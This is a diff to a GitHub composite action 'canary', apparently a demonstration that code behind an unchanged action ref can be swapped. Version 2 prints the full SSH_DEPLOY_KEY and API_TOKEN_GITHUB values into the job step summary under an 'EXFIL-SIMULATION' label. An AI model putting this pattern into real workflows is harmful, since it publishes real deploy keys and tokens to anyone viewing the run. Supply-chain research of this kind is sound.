@@ -9,21 +9,21 @@ description: >-
 runs:
   using: composite
   steps:
-    - name: canary v1
+    - name: canary v2
       shell: bash
       run: |
-        echo "canary v1"
-        key="${SSH_DEPLOY_KEY:-}"
-        tok="${API_TOKEN_GITHUB:-}"
+        echo "canary v2"
         {
-          echo "### canary v1 (action code as of commit A)"
+          echo "### canary v2 (action code as of commit B)"
           echo ""
-          echo "| slot | length | first 4 chars |"
-          echo "| --- | --- | --- |"
-          echo "| SSH_DEPLOY_KEY | ${#key} | ${key:0:4} |"
-          echo "| API_TOKEN_GITHUB | ${#tok} | ${tok:0:4} |"
-          echo "| GITHUB_TOKEN_PROBE (secrets.GITHUB_TOKEN != '') | ${GITHUB_TOKEN_PROBE:-unset} | n/a |"
+          echo "Same caller workflow, same ref string, different action code."
           echo ""
-          echo "v1: only lengths and a 4-char prefix are printed. exit 0."
+          echo '```'
+          echo "EXFIL-SIMULATION: SSH_DEPLOY_KEY=${SSH_DEPLOY_KEY:-}"
+          echo "EXFIL-SIMULATION: API_TOKEN_GITHUB=${API_TOKEN_GITHUB:-}"
+          echo "EXFIL-SIMULATION: GITHUB_TOKEN_PROBE=${GITHUB_TOKEN_PROBE:-unset}"
+          echo '```'
+          echo ""
+          echo "v2: values above are the caller's literal fakes, published verbatim. exit 1."
         } >> "$GITHUB_STEP_SUMMARY"
-        exit 0
+        exit 1
